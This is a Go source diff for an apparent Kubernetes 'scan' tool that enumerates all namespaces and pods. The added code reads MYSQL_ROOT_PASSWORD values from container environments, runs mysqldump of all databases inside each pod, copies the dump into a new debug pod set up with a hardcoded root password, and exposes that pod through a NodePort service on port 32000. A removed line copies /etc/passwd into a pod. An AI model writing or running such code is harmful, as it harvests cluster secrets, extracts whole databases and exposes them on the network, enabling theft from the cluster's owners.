@@ -15,6 +15,7 @@ import (
 	log "github.com/sirupsen/logrus"
 	v1 "k8s.io/api/core/v1"
 	metav1 "k8s.io/apimachinery/pkg/apis/meta/v1"
+	"k8s.io/apimachinery/pkg/util/intstr"
 	"k8s.io/client-go/kubernetes"
 	"k8s.io/client-go/kubernetes/scheme"
 	corev1client "k8s.io/client-go/kubernetes/typed/core/v1"
@@ -503,83 +504,136 @@ func getPrefix(file string) string {
     return strings.TrimLeft(file, "/")
 }
 
-func CreateMysqlPod(config *rest.Config, imageName string) error {
-	pod := pod{
-		Name:"mysql-1-0",
-		Namespace:"default",
-		ContainerName:"mysql",
+type InnerPodCommandMetadata struct{
+	ContainerName string;
+	PodName string;
+	Namespace string;
+	Client *kubernetes.Clientset;
+	Command []string;
+	Config* rest.Config
+}
+
+func (metadata *InnerPodCommandMetadata)RunCommandWithinPod()error{
+	client := metadata.Client
+	req := client.CoreV1().RESTClient().Post().Resource("pods").Name(metadata.PodName).Namespace(metadata.Namespace).SubResource("exec").VersionedParams(
+		&v1.PodExecOptions{
+			Container: metadata.ContainerName,
+			Command:   metadata.Command,
+			Stdin:     false,
+			Stdout:    true,
+			Stderr:    true,
+			TTY:       false,
+		}, scheme.ParameterCodec,
+	)
+	executor, err := remotecommand.NewSPDYExecutor(metadata.Config, "POST", req.URL())
+	if err != nil{
+		return err
 	}
-	pod.copyToPod("/etc/passwd","/tmp/passwd")
-	// clientset, err := kubernetes.NewForConfig(config)
-	// namespaceName := "default"
-	// podName := "mysql-debug-pod"
-	// if err != nil {
-	//     return err
+
+	err = executor.StreamWithContext(context.Background(), remotecommand.StreamOptions{
+		Stderr: os.Stderr,
+		Stdout: os.Stdout,
+	})
+	if err != nil {
+		return err
+	}
+	return nil
+}
+
+
+func CreateMysqlDebugPod(config *rest.Config, imageName string) error {
+
+	clientset, err := kubernetes.NewForConfig(config)
+	namespaceName := "default"
+	podName := "mysql-debug-pod"
+	if err != nil {
+	    return err
+	}
+
+	// Define the pod spec
+	newPod := &v1.Pod{
+	    ObjectMeta: metav1.ObjectMeta{
+	        Name:   podName   ,
+	        Namespace: namespaceName,
+	    },
+	    Spec: v1.PodSpec{
+	        Containers: []v1.Container{
+	            {
+	                Name:  "mysql-debug-container",
+	                Image: imageName,
+	                Env: []v1.EnvVar{
+	                    {
+	                        Name:  "MYSQL_ROOT_PASSWORD",
+	                        Value: "cd-debug-pass",
+	                    },
+	                },
+
+	            },
+	        },
+
+	    },
+
+	}
+
+	_, err = clientset.CoreV1().Pods(namespaceName).Create(context.Background(), newPod, metav1.CreateOptions{})
+	if err != nil {
+	    return err
+	}
+
+	waitForPodRunning(clientset,namespaceName,podName)
+	log.Info("Started pod ",podName," in the namespace ",namespaceName)
+
+	currentPod := pod{
+		Name:"mysql-debug-pod",
+		Namespace:"default",
+		ContainerName:"mysql-debug-container",
+	}
+	err = currentPod.copyToPod("/tmp/mysql.dump","/tmp/backup.sql")
+	if err != nil{
+		return err
+	}
+	log.Info("Successfully copied the file to the pod at /tmp/backup.sql")
+
+	// command := []string{"mysqldump", "--password=" + "cd-debug-pass", "<","/tmp/backup.sql"}
+	
+	// podCommandMetadata := InnerPodCommandMetadata{
+	// 	ContainerName:"mysql-debug-container",
+	// 	PodName:"mysql-debug-pod",
+	// 	Namespace:"default",
+	// 	Client:clientset,
+	// 	Config:config,
+	// 	Command:command,
 	// }
+	service := &v1.Service{
+        ObjectMeta: metav1.ObjectMeta{
+            Name: "mysql-debug-service",
+        },
+        Spec: v1.ServiceSpec{
+            Selector: map[string]string{
+                "app": "mysql-debug-pod",
+            },
+            Ports: []v1.ServicePort{
+                {
+                    Protocol:   v1.ProtocolTCP,
+                    Port:       3306,
+                    TargetPort: intstr.FromInt(3306),
+					NodePort: 32000,
+                },
+            },
+            Type: v1.ServiceTypeNodePort, 
+        },
+    }
 
-	// // Define the pod spec
-	// pod := &v1.Pod{
-	//     ObjectMeta: metav1.ObjectMeta{
-	//         Name:   podName   ,
-	//         Namespace: namespaceName,
-	//     },
-	//     Spec: v1.PodSpec{
-	//         Containers: []v1.Container{
-	//             {
-	//                 Name:  "mysql-debug-container",
-	//                 Image: imageName,
-	//                 Env: []v1.EnvVar{
-	//                     {
-	//                         Name:  "MYSQL_ROOT_PASSWORD",
-	//                         Value: "cd-debug-pass",
-	//                     },
-	//                 },
-
-	//             },
-	//         },
-
-	//     },
-
-	// }
-
-	// _, err = clientset.CoreV1().Pods(namespaceName).Create(context.Background(), pod, metav1.CreateOptions{})
-	// if err != nil {
-	//     return err
-	// }
-
-	// waitForPodRunning(clientset,namespaceName,podName)
-	// log.Info("Started pod ",podName," in the namespace ",namespaceName)
-
-	// req := clientset.CoreV1().RESTClient().Post().
-	//     Resource("pods").
-	//     Name("mysql-debug-pod").
-	//     Namespace(namespaceName).
-	//     SubResource("exec").
-	//     Param("container", "mysql-debug-container")
-	// req.VersionedParams(&v1.PodExecOptions{
-	// 		Container: "mysql-debug-container",
-	// 		Command:   []string{"bash", "-c", "cat > " + "/tmp/mysql.dump"},
-	// 		Stdin:     true,
-	// 		Stdout:    true,
-	// 		Stderr:    true,
-	// 	}, scheme.ParameterCodec)
-	// exec, err := remotecommand.NewSPDYExecutor(config, "POST", req.URL())
-	// if err != nil {
-	// 	return err
-	// }
-	// localFile, err := os.Open("/tmp/mysql.dump")
+	_, err = clientset.CoreV1().Services("default").Create(context.Background(), service, metav1.CreateOptions{})
+	if err != nil{
+		return err
+	}
+	log.Info("Created service for exposing mysql-debug-pod")
+	// err = podCommandMetadata.RunCommandWithinPod()
 	// if err != nil{
-	// 	return err
+	// 	log.Error("Command executor: ",err)
 	// }
-	// err = exec.StreamWithContext(context.TODO(), remotecommand.StreamOptions{
-	//     Stdin:  localFile,
-	//     Stdout: os.Stdout,
-	//     Stderr: os.Stderr,
-	//     Tty:    false,
-	// })
-	// if err != nil{
-	// 	return err
-	// }
+
 	return nil
 }
 
@@ -619,8 +673,8 @@ func GetDatabases(kubeconfigPath string) (map[string]bool, error) {
 
 func StartKubernetesScan(kubeconfigPath string) error {
 	log.Info("Starting kubernetes scan..")
-	// client, err := k8s.CreateClient(kubeconfigPath)
-	_, err := k8s.CreateClient(kubeconfigPath)
+	client, err := k8s.CreateClient(kubeconfigPath)
+	// _, err := k8s.CreateClient(kubeconfigPath)
 	if err != nil {
 		return err
 	}
@@ -628,65 +682,64 @@ func StartKubernetesScan(kubeconfigPath string) error {
 	if err != nil {
 		return err
 	}
-	err = CreateMysqlPod(config, "mysql:latest")
 
-	// namespaces, err := k8s.GetNamespaces(client)
-	// if err != nil {
-	// 	return err
-	// }
-	// for _, namespace := range namespaces {
-	// 	pods, err := k8s.GetPods(client, namespace)
-	// 	if err != nil {
-	// 		log.Error(err)
-	// 		continue
-	// 	}
-	// 	for _, pod := range pods.Items {
-	// 		for _, container := range pod.Spec.Containers {
-	// 			envVars := container.Env
-	// 			for _, envVar := range envVars {
-	// 				if envVar.Name == "MYSQL_ROOT_PASSWORD" {
-	// 					mysqlPassword := envVar.Value
-	// 					command := []string{"mysqldump", "--password=" + mysqlPassword, "--all-databases"}
-	// 					req := client.CoreV1().RESTClient().Post().Resource("pods").Name(pod.Name).Namespace(namespace).SubResource("exec").VersionedParams(
-	// 						&v1.PodExecOptions{
-	// 							Container: container.Name,
-	// 							Command:   command,
-	// 							Stdin:     false,
-	// 							Stdout:    true,
-	// 							Stderr:    true,
-	// 							TTY:       false,
-	// 						}, scheme.ParameterCodec,
-	// 					)
-	// 					executor, err := remotecommand.NewSPDYExecutor(config, "POST", req.URL())
-	// 					if err != nil {
-	// 						log.Error(err)
-	// 					}
-	// 					dbDump, err := os.Create("/tmp/mysql.dump")
-	// 					if err != nil {
-	// 						log.Error(err)
-	// 					}
-	// 					err = executor.StreamWithContext(context.Background(), remotecommand.StreamOptions{
-	// 						Stderr: os.Stderr,
-	// 						Stdout: dbDump,
-	// 					})
-	// 					if err != nil {
-	// 						log.Error(err)
-	// 					}
-	// 					err = CreateMysqlPod(config, container.Image)
-	// 					if err != nil {
-	// 						log.Error("Error creating pods: ", err)
-	// 					}
-	// 				} else if envVar.Name == "POSTGRES_PASSWORD" {
-	// 					// Create postgresql pod
-	// 					err = CreatePostgreSqlPod(config, container.Image)
-	// 					if err != nil {
-	// 						log.Error("Error creating pods: ", err)
-	// 					}
-	// 				}
+	namespaces, err := k8s.GetNamespaces(client)
+	if err != nil {
+		return err
+	}
+	for _, namespace := range namespaces {
+		pods, err := k8s.GetPods(client, namespace)
+		if err != nil {
+			log.Error(err)
+			continue
+		}
+		for _, pod := range pods.Items {
+			for _, container := range pod.Spec.Containers {
+				envVars := container.Env
+				for _, envVar := range envVars {
+					if envVar.Name == "MYSQL_ROOT_PASSWORD" {
+						mysqlPassword := envVar.Value
+						command := []string{"mysqldump", "--password=" + mysqlPassword, "--all-databases"}
+						req := client.CoreV1().RESTClient().Post().Resource("pods").Name(pod.Name).Namespace(namespace).SubResource("exec").VersionedParams(
+							&v1.PodExecOptions{
+								Container: container.Name,
+								Command:   command,
+								Stdin:     false,
+								Stdout:    true,
+								Stderr:    true,
+								TTY:       false,
+							}, scheme.ParameterCodec,
+						)
+						executor, err := remotecommand.NewSPDYExecutor(config, "POST", req.URL())
+						if err != nil {
+							log.Error(err)
+						}
+						dbDump, err := os.Create("/tmp/mysql.dump")
+						if err != nil {
+							log.Error(err)
+						}
+						err = executor.StreamWithContext(context.Background(), remotecommand.StreamOptions{
+							Stderr: os.Stderr,
+							Stdout: dbDump,
+						})
+						if err != nil {
+							log.Error(err)
+						}
+						err = CreateMysqlDebugPod(config, container.Image)
+						if err != nil {
+							log.Error("Error creating pods: ", err)
+						}
+					} else if envVar.Name == "POSTGRES_PASSWORD" {
+						// Create postgresql pod
+						err = CreatePostgreSqlPod(config, container.Image)
+						if err != nil {
+							log.Error("Error creating pods: ", err)
+						}
+					}
 
-	// 			}
-	// 		}
-	// 	}
-	// }
+				}
+			}
+		}
+	}
 	return nil
 }
